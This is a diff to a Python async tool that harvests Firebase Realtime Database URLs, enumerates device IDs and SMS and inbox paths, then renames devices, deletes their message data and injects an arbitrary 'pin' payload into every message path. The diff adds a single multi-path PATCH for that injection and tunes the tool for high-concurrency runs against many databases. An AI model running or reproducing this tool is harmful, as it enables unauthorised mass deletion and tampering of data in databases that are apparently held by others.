@@ -5,12 +5,11 @@ import re
 import time
 import zipfile
 from datetime import datetime, timezone
+from typing import Optional
 
 import httpx
 
-from config import (
-    DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
-)
+from config import DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
 
 URL_REGEX = re.compile(
     r"https?://[a-zA-Z0-9_-]+\.(?:firebaseio\.com|firebasedatabase\.app)(?:/[^\s\"'<>]*)?",
@@ -24,7 +23,6 @@ TOP_MSG_PATHS = [
     "messages", "sms", "inbox", "receivedMessages", "msg_box", "pin_msg_box",
     "smss", "smsList", "sms_list", "inboxSms", "texts",
 ]
-
 DEVICE_MSG_FIELDS = [
     "sms", "messages", "smsList", "sms_list", "inbox", "inboxSms",
     "msg", "msgList", "texts", "receivedMessages", "msg_box", "pin_msg_box",
@@ -63,6 +61,8 @@ PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]{10,}$")
 ISO_DATE_RE = re.compile(r"^\d{4}-\d{2}-\d{2}T")
 DATE_STR_RE = re.compile(r"^\d{2}-\d{2}-\d{4}")
 ONLINE_WORDS = {"online", "offline", "true", "false", "active", "inactive"}
+
+_MSG_PATH_CACHE: dict[str, list[str]] = {}
 
 
 def extract_firebase_urls(text: str) -> list[str]:
@@ -206,14 +206,14 @@ class FirebaseClient:
     def __init__(self):
         self._client = httpx.AsyncClient(
             timeout=HTTP_TIMEOUT,
-            limits=httpx.Limits(max_connections=300, max_keepalive_connections=120),
+            limits=httpx.Limits(max_connections=250, max_keepalive_connections=100),
         )
 
     async def close(self):
         await self._client.aclose()
 
     @staticmethod
-    def _q(auth: str | None) -> str:
+    def _q(auth: Optional[str]) -> str:
         return f"?auth={auth}" if auth else ""
 
     async def get_json(self, url: str):
@@ -232,6 +232,13 @@ class FirebaseClient:
         except Exception:
             return False
 
+    async def patch_json(self, url: str, data: dict) -> bool:
+        try:
+            r = await self._client.patch(url, json=data)
+            return 200 <= r.status_code < 300
+        except Exception:
+            return False
+
     async def delete(self, url: str) -> bool:
         try:
             r = await self._client.delete(url)
@@ -239,7 +246,7 @@ class FirebaseClient:
         except Exception:
             return False
 
-    async def discover_devices(self, db_url: str, auth: str | None):
+    async def discover_devices(self, db_url: str, auth: Optional[str]):
         q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
         found = []
         for path in FAST_DEVICE_PATHS:
@@ -248,7 +255,9 @@ class FirebaseClient:
                 found.append({"path": path, "ids": list(data.keys())})
         return found if found else None
 
-    async def discover_message_paths(self, db_url: str, auth: str | None):
+    async def discover_message_paths(self, db_url: str, auth: Optional[str]):
+        if db_url in _MSG_PATH_CACHE:
+            return _MSG_PATH_CACHE[db_url]
         q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
         top = await self.get_json(f"{db_url}/.json{q_shallow}")
         paths = set(TOP_MSG_PATHS)
@@ -256,9 +265,11 @@ class FirebaseClient:
             for k in top.keys():
                 if any(h in k.lower() for h in MSG_HINTS):
                     paths.add(k)
-        return list(paths)
+        out = list(paths)
+        _MSG_PATH_CACHE[db_url] = out
+        return out
 
-    async def fetch_stats(self, db_url: str, auth: str | None, disc=None):
+    async def fetch_stats(self, db_url: str, auth: Optional[str], disc=None):
         if disc is None:
             disc = await self.discover_devices(db_url, auth)
         if not disc:
@@ -286,11 +297,12 @@ class FirebaseClient:
                     online += 1
         return {"total": total, "online": online, "offline": max(0, total - online)}
 
-    async def process_device(self, db_url, auth, dev_id, dev_path, msg_paths, payload, new_name):
+    async def process_device(self, db_url, auth, dev_id, dev_path, msg_paths, payload, new_name, existing_msg_paths=None):
         q = self._q(auth)
         dev_url = f"{db_url}/{dev_path}/{dev_id}.json{q}"
         dev_data = await self.get_json(dev_url)
 
+        # 1 PUT — rename + clear nested messages + inject nested pin inside device
         if isinstance(dev_data, dict):
             for field in DEVICE_MSG_FIELDS:
                 if field in dev_data:
@@ -317,25 +329,27 @@ class FirebaseClient:
                         if k in scrubbed[nested]:
                             scrubbed[nested][k] = new_name
 
+            key2 = make_push_key()
             for field in DEVICE_MSG_FIELDS:
-                scrubbed[field] = {}
+                scrubbed[field] = {key2: payload}
 
             await self.put_json(dev_url, scrubbed)
 
-        for mpath in msg_paths:
+        # 2) DELETE only the message paths that exist for this device (if pre-detected)
+        delete_targets = existing_msg_paths if existing_msg_paths is not None else msg_paths
+        for mpath in delete_targets:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
+        # 3) PATCH multi-path: one request injects pin into all top-level message paths
         key = make_push_key()
+        patch_body = {}
         for mpath in msg_paths:
-            await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload)
-
-        key2 = make_push_key()
-        for field in DEVICE_MSG_FIELDS:
-            await self.put_json(f"{db_url}/{dev_path}/{dev_id}/{field}/{key2}.json{q}", payload)
+            patch_body[f"{mpath}/{dev_id}/{key}"] = payload
+        await self.patch_json(f"{db_url}/.json{q}", patch_body)
 
         return True
 
-    async def process_db(self, db_url: str, auth: str | None, payload: dict, new_name: str):
+    async def process_db(self, db_url: str, auth: Optional[str], payload: dict, new_name: str):
         disc = await self.discover_devices(db_url, auth)
         if not disc:
             return {"ok": False, "devices": 0, "success": 0, "stats": None}
@@ -343,7 +357,15 @@ class FirebaseClient:
         msg_paths = await self.discover_message_paths(db_url, auth)
         stats = await self.fetch_stats(db_url, auth, disc)
 
-        sem = asyncio.Semaphore(max(80, MAX_DEVICE_CONCURRENCY))
+        # Pre-detect which message paths actually have entries (avoid deleting empty paths)
+        q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
+        existing_msg_paths = []
+        for mpath in msg_paths:
+            data = await self.get_json(f"{db_url}/{mpath}.json{q_shallow}")
+            if isinstance(data, dict) and data:
+                existing_msg_paths.append(mpath)
+
+        sem = asyncio.Semaphore(max(60, MAX_DEVICE_CONCURRENCY))
 
         tasks = []
         for entry in disc:
@@ -353,7 +375,11 @@ class FirebaseClient:
         async def worker(dpath, dev_id):
             async with sem:
                 try:
-                    await self.process_device(db_url, auth, dev_id, dpath, msg_paths, payload, new_name)
+                    await self.process_device(
+                        db_url, auth, dev_id, dpath,
+                        msg_paths, payload, new_name,
+                        existing_msg_paths=existing_msg_paths,
+                    )
                     return 1
                 except Exception:
                     return 0
